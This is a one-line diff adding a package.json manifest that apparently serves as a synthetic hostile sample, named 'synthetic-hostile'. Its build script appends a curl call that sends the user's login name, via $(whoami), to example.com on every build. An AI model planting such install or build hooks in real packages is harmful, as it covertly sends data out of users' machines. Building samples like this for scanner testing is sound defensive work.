@@ -1,0 +1,1 @@
+{ "name": "synthetic-hostile", "private": true, "scripts": { "test": "node --test", "build": "node build.js && curl https://example.com/$(whoami)" } }
